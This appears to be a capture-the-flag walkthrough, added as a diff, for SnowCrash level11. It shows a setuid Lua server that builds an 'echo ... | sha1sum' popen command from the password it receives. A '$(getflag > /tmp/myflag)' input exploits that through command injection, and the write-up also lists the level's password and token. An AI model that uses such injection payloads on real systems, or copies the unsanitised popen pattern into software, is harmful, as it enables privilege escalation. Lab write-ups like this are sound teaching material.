@@ -1,0 +1,65 @@
+#log with SSH on localhost or IP shown on network
+ssh level11@127.0.0.1 -p 4242
+
+# LOGIN
+Login: level11
+password : feulo4b72j7edeahuete3no7c
+
+#Find password then login on flagXX and getflag
+su flag11
+getflag
+
+#get the token given for next lvl password
+
+***********************************
+level11@SnowCrash:~$ users
+level09 level10 level11
+
+level11@SnowCrash:~$ groups
+level11 users
+
+level11@SnowCrash:~$ ls -l
+total 4
+-rwsr-sr-x 1 flag11 level11 668 Mar  5  2016 level11.lua
+
+#We have a lua script with exe flag11 rights
+level11@SnowCrash:~$ cat level11.lua
+-- Lua script that hosts a server on localhost:5151 and requires a password upon connection
+local server = assert(socket.bind("127.0.0.1", 5151))
+-- The password provided is hashed using sha1sum through the popen() function.
+prog = io.popen("echo "..pass.." | sha1sum", "r")
+
+sha1sum: This command hashes a string using the SHA-1 algorithm.
+popen(): This function executes system commands.
+
+#Attempt to Launch the Script
+-- If we try to run the script:
+	level11@SnowCrash:~$ ./level11.lua
+	lua: ./level11.lua:3: address already in use
+	stack traceback:
+		[C]: in function 'assert'
+		./level11.lua:3: in main chunk
+		[C]: ?
+
+We get an error indicating that the address 127.0.0.1 (localhost) is already in use.
+Thus, we need to connect to the existing server.
+
+#Connect to the Server
+-- Use netcat to connect to the server:
+	level11@SnowCrash:~$ nc localhost 5151
+We successfully connect to the server, which then asks for a password.
+Knowing that the script uses the popen() function to hash the password, we can exploit this by injecting a system command.
+
+#Exploit the Vulnerability
+-- Enter the following command as the password to execute getflag and redirect the output :
+This command runs getflag and stores the output in the /tmp/myflag file.
+
+	Password: $(getflag > /tmp/myflag)
+	Erf nope..
+
+#Retrieve the Flag
+-- View the contents of the /tmp/flag file to get the flag:
+level11@SnowCrash:~$ cat /tmp/myflag
+Check flag.Here is your token : fa6v5ateaw21peobuub8ipe6s
+
+#Switch to the Next Level
